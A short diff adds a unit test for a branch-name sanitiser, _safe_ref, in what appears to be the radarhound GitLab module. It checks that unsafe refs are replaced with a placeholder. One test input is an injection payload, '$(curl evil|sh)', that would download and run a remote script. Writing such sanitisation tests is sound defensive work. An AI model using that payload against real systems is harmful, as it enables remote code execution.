@@ -121,6 +121,13 @@ class MrFetchTest(unittest.TestCase):
         self.assertNotIn("--no-tags", err.getvalue())
         self.assertIn("git fetch gitlab <target branch>", err.getvalue())
 
+    def test_a_branch_name_with_shell_characters_is_not_printed(self):
+        from radarhound import gitlab as gitlab_mod
+
+        self.assertEqual(gitlab_mod._safe_ref("release/1.2"), "release/1.2")
+        for bad in ("$(curl evil|sh)", "-x", "a;b", "a b", ""):
+            self.assertEqual(gitlab_mod._safe_ref(bad), "<target branch>")
+
 class StaleBaseTest(unittest.TestCase):
     """The base is behind the same branch on another remote (#40)."""
 
